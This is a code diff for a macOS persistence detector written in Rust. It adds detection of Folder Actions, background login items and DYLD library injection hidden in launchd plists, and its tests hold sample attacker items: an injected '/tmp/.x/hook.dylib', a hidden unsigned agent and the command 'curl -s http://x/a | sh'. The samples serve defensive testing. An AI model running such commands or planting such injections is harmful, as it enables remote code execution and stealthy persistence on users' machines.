@@ -88,14 +88,97 @@ fn tag(s: &str, name: &str) -> String {
 pub const LOGIN_HOOK: &str = "登录钩子";
 pub const EMOND: &str = "emond 规则";
 pub const STARTUP_ITEMS: &str = "旧式启动项";
+/// 文件夹操作（Folder Actions）：往某个文件夹放入文件时自动执行 AppleScript，用户级、无需管理员
+pub const FOLDER_ACTIONS: &str = "文件夹操作脚本";
 
-/// 是否 macOS 冷门驻留点（以 root 运行，由守护进程比对）
+/// macOS 后台登录项（系统设置 → 通用 → 登录项里的「允许在后台」）：App 通过 SMAppService 把助手注册进
+/// 后台任务管理（BTM），文件在 App 包里而不在 LaunchAgents 目录，文件监控看不到；按有无开发者签名分开
+pub const BTM: &str = "后台登录项";
+pub const BTM_UNSIGNED: &str = "后台登录项（无开发者签名）";
+
+/// 是否只有 root 能完整读取的 macOS 驻留点（由守护进程比对）
 pub fn is_root_item(item: &StartupItem) -> bool {
-    matches!(item.location.as_str(), LOGIN_HOOK | EMOND | STARTUP_ITEMS)
+    matches!(item.location.as_str(), LOGIN_HOOK | EMOND | STARTUP_ITEMS | BTM | BTM_UNSIGNED)
+}
+
+/// 解析 `sfltool dumpbtm`：每条记录以 `#序号:` 开头，下面是 `键: 值` 行。
+/// 只取已启用的登录项 / 代理 / 守护进程；legacy（LaunchAgents 目录里的 plist）已由文件监控覆盖，苹果自带的跳过
+pub fn parse_dumpbtm(text: &str) -> Vec<StartupItem> {
+    let mut out: Vec<StartupItem> = Vec::new();
+    let mut rec: Vec<(String, String)> = Vec::new();
+    let flush = |rec: &mut Vec<(String, String)>, out: &mut Vec<StartupItem>| {
+        if let Some(item) = btm_record(rec) {
+            if !out.contains(&item) {
+                out.push(item);
+            }
+        }
+        rec.clear();
+    };
+    for line in text.lines() {
+        let t = line.trim();
+        if t.starts_with('#') && t.ends_with(':') && t[1..t.len() - 1].chars().all(|c| c.is_ascii_digit()) {
+            flush(&mut rec, &mut out);
+        } else if let Some((k, v)) = t.split_once(": ") {
+            rec.push((k.trim().to_string(), v.trim().to_string()));
+        }
+    }
+    flush(&mut rec, &mut out);
+    out
+}
+
+fn btm_record(rec: &[(String, String)]) -> Option<StartupItem> {
+    let get = |k: &str| rec.iter().find(|(key, _)| key == k).map(|(_, v)| v.as_str()).filter(|v| !v.is_empty() && *v != "(null)");
+    let kind = get("Type")?.to_ascii_lowercase();
+    if kind.contains("legacy") || !["login item", "agent", "daemon"].iter().any(|k| kind.contains(k)) {
+        return None;
+    }
+    let enabled = get("Disposition").is_some_and(|d| d.trim_start_matches('[').split([',', ']']).any(|w| w.trim() == "enabled"));
+    let ident = get("Identifier").unwrap_or_default();
+    let team = get("Team Identifier");
+    if !enabled || team == Some("Apple") || ident.trim_start_matches(|c: char| c.is_ascii_digit() || c == '.').starts_with("com.apple.") {
+        return None;
+    }
+    let command = get("Executable Path")
+        .map(str::to_string)
+        .or_else(|| get("URL").map(|u| u.trim_start_matches("file://").replace("%20", " ")))?;
+    let name = get("Name").or(get("Parent Identifier")).unwrap_or(ident).to_string();
+    let location = if team.is_some() { BTM } else { BTM_UNSIGNED };
+    Some(StartupItem { location: location.into(), name, command, path: String::new() })
 }
 
 /// 新增启动项的判定：None 表示只记日志
+/// launchd plist 的启动命令：Program / ProgramArguments，前面带上 plist 设置的 `DYLD_*` 环境变量
+/// （`DYLD_INSERT_LIBRARIES=/x.dylib /usr/bin/foo`），让注入藏在环境变量里的驻留也能被看见、被基线比对
+pub fn launchd_command(v: &serde_json::Value) -> String {
+    let args: Vec<&str> = v.get("ProgramArguments").and_then(|x| x.as_array()).map(|a| a.iter().filter_map(|s| s.as_str()).collect()).unwrap_or_default();
+    let program = v.get("Program").and_then(|x| x.as_str());
+    let command = match program {
+        Some(p) if args.len() > 1 => format!("{p} {}", args[1..].join(" ")),
+        Some(p) => p.to_string(),
+        None => args.join(" "),
+    };
+    let mut env: Vec<String> = v
+        .get("EnvironmentVariables")
+        .and_then(|x| x.as_object())
+        .map(|m| m.iter().filter(|(k, _)| k.starts_with("DYLD_")).filter_map(|(k, val)| val.as_str().map(|s| format!("{k}={s}"))).collect())
+        .unwrap_or_default();
+    env.sort();
+    env.push(command);
+    env.join(" ")
+}
+
+/// 命令前缀里的 `DYLD_*=` 环境变量交给动态库注入判定，取最高风险；被持久化的注入至少按高危
+fn injected_env(command: &str) -> Option<(Severity, String)> {
+    let env: Vec<String> = command.split(' ').take_while(|t| t.starts_with("DYLD_") && t.contains('=')).map(String::from).collect();
+    let worst = super::dyld_inject::judge(&env, |lib| std::path::Path::new(lib).exists()).into_iter().max_by_key(|i| i.severity.weight())?;
+    let severity = if worst.severity == Severity::Critical { Severity::Critical } else { Severity::High };
+    Some((severity, format!("启动项通过 {} 给程序注入 {}：{}", worst.variable, worst.library, worst.why)))
+}
+
 pub fn assess(item: &StartupItem) -> Option<(Severity, String)> {
+    if let Some(found) = injected_env(&item.command) {
+        return Some(found);
+    }
     if let Some((sev, why)) = item.risk() {
         return Some((sev, why.to_string()));
     }
@@ -103,6 +186,8 @@ pub fn assess(item: &StartupItem) -> Option<(Severity, String)> {
         LOGIN_HOOK => Some("登录 / 注销时以管理员身份自动执行，现代软件已不再使用这种方式"),
         EMOND => Some("系统事件触发时以管理员身份执行命令，是已知的隐蔽驻留手法"),
         STARTUP_ITEMS => Some("开机以管理员身份运行的旧式启动项，新系统已弃用"),
+        BTM_UNSIGNED => Some("没有开发者签名的程序注册成了后台登录项"),
+        FOLDER_ACTIONS => Some("文件夹里出现新文件时会自动执行这个脚本，正常软件几乎不用，是已知的隐蔽驻留手法"),
         _ => None,
     };
     if let Some(why) = rare {
@@ -152,9 +237,15 @@ pub fn attack(item: &StartupItem) -> Vec<String> {
         LOGIN_HOOK => "T1037.002",
         EMOND => "T1546.014",
         STARTUP_ITEMS => "T1037.005",
+        BTM | BTM_UNSIGNED => "T1547.015",
+        FOLDER_ACTIONS => "T1546.015",
         _ => "T1547.001",
     };
-    vec![t.into()]
+    let mut out = vec![t.to_string()];
+    if injected_env(&item.command).is_some() {
+        out.push("T1574.006".into());
+    }
+    out
 }
 
 impl super::baseline::Keyed for StartupItem {
@@ -166,6 +257,27 @@ impl super::baseline::Keyed for StartupItem {
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    #[test]
+    fn launchd_env_injection_is_visible_and_flagged() {
+        let v = serde_json::json!({
+            "Label": "com.update.helper",
+            "ProgramArguments": ["/usr/bin/true", "--daemon"],
+            "EnvironmentVariables": { "PATH": "/usr/bin", "DYLD_INSERT_LIBRARIES": "/tmp/.x/hook.dylib" }
+        });
+        let command = launchd_command(&v);
+        assert_eq!(command, "DYLD_INSERT_LIBRARIES=/tmp/.x/hook.dylib /usr/bin/true --daemon");
+        let item = StartupItem { location: "用户启动代理".into(), name: "com.update.helper".into(), command, path: String::new() };
+        let (sev, why) = assess(&item).unwrap();
+        assert_eq!(sev, Severity::Critical);
+        assert!(why.contains("hook.dylib"), "{why}");
+        assert!(attack(&item).contains(&"T1574.006".to_string()));
+
+        let plain = serde_json::json!({ "Program": "/usr/bin/true", "EnvironmentVariables": { "LANG": "C" } });
+        assert_eq!(launchd_command(&plain), "/usr/bin/true");
+        let item = StartupItem { location: "用户启动代理".into(), name: "x".into(), command: launchd_command(&plain), path: String::new() };
+        assert_eq!(assess(&item).unwrap().0, Severity::Medium);
+    }
 
     const XML: &str = r#"<?xml version="1.0" encoding="UTF-16"?>
 <!-- \Microsoft\Windows\Defrag\ScheduledDefrag -->
@@ -219,6 +331,69 @@ mod tests {
         }
         let net = StartupItem { location: LOGIN_HOOK.into(), name: "LoginHook".into(), command: "curl -s http://x/a | sh".into(), path: String::new() };
         assert_eq!(assess(&net).unwrap().0, Severity::Critical);
+    }
+
+    const DUMPBTM: &str = "========================
+ Records for UID 501 : 4B7C2D1E-0000-0000-0000-000000000000
+========================
+
+ ServiceManagement Background Items:
+ #1:
+                 UUID: 1A
+                 Name: Docker
+       Developer Name: Docker Inc
+      Team Identifier: 9BNSXJN65R
+                 Type: legacy daemon (0x10010)
+          Disposition: [enabled, allowed, visible, notified] (0xb)
+           Identifier: com.docker.vmnetd
+                  URL: file:///Library/LaunchDaemons/com.docker.vmnetd.plist
+      Executable Path: /Library/PrivilegedHelperTools/com.docker.vmnetd
+ #2:
+                 UUID: 2B
+                 Name: Rectangle
+       Developer Name: Ryan Hanson
+      Team Identifier: XSYZ3E4B7D
+                 Type: login item (0x4)
+          Disposition: [enabled, allowed, visible, notified] (0xb)
+           Identifier: 4.com.knollsoft.Rectangle.Launcher
+                  URL: file:///Applications/Rectangle.app/Contents/Library/LoginItems/Launcher.app/
+ #3:
+                 UUID: 3C
+                 Name: updater
+      Team Identifier: (null)
+                 Type: agent (0x8)
+          Disposition: [enabled, allowed, visible, notified] (0xb)
+           Identifier: 8.com.sys.updater
+                  URL: file:///Users/demo/Library/Application%20Support/.u/agent.plist
+      Executable Path: /Users/demo/Library/Application Support/.u/agent
+ #4:
+                 UUID: 4D
+                 Name: Old Helper
+      Team Identifier: AAAAAAAAAA
+                 Type: login item (0x4)
+          Disposition: [disabled, allowed, visible, notified] (0xa)
+           Identifier: 4.com.old.helper
+ #5:
+                 UUID: 5E
+                 Name: Safari
+      Team Identifier: Apple
+                 Type: login item (0x4)
+          Disposition: [enabled, allowed, visible, notified] (0xb)
+           Identifier: 4.com.apple.Safari.helper
+";
+
+    #[test]
+    fn dumpbtm_keeps_enabled_non_legacy_third_party() {
+        let items = parse_dumpbtm(DUMPBTM);
+        assert_eq!(items.len(), 2, "{items:?}");
+        assert_eq!(items[0].location, BTM);
+        assert_eq!(items[0].command, "/Applications/Rectangle.app/Contents/Library/LoginItems/Launcher.app/");
+        assert_eq!(assess(&items[0]).unwrap().0, Severity::Medium);
+        assert_eq!(items[1].location, BTM_UNSIGNED);
+        assert_eq!(items[1].command, "/Users/demo/Library/Application Support/.u/agent");
+        assert_eq!(assess(&items[1]).unwrap().0, Severity::High);
+        assert!(items.iter().all(is_root_item));
+        assert_eq!(attack(&items[1]), vec!["T1547.015".to_string()]);
     }
 
     #[test]
